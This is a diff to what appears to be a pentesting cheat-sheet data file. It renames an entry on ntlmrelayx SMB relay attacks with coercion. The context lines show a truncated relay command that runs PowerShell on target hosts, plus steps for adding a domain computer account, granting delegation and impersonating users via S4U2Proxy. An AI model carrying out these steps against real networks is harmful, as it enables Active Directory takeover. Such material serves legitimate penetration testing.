@@ -88,10 +88,10 @@ sudo ntlmrelayx.py -tf targets.txt -smb2support --no-http-server -c "powershell 
 ##### END EXPLOITATION`
             },
             {
-                title: "ntlmrelayx - smb relay (with coerce/ coercion)",
+                title: "ntlmrelayx # SMB relay attack (with coerce/ coercion)",
                 explanation: "Use 'ntlmrelayx' with nxc coerce_plus module to perform SMB relay attacks in an Active Directory environment.",
                 language: bash,
-                command: "ntlmrelayx - smb relay # (with coerce/ coercion)",
+                command: "ntlmrelayx # SMB relay attack (with coerce/ coercion)",
                 command_variation: `##### DESCRIPTION
 # In order to perform an SMB relay attack with coercion, you can use ntlmrelayx with the coerce_plus module of nxc. This will allow you to coerce a target machine to authenticate to you, which will then add a computer account to the domain, add delegation rights to that account and allow it to impersonate users on the target system via S4U2Proxy.
 
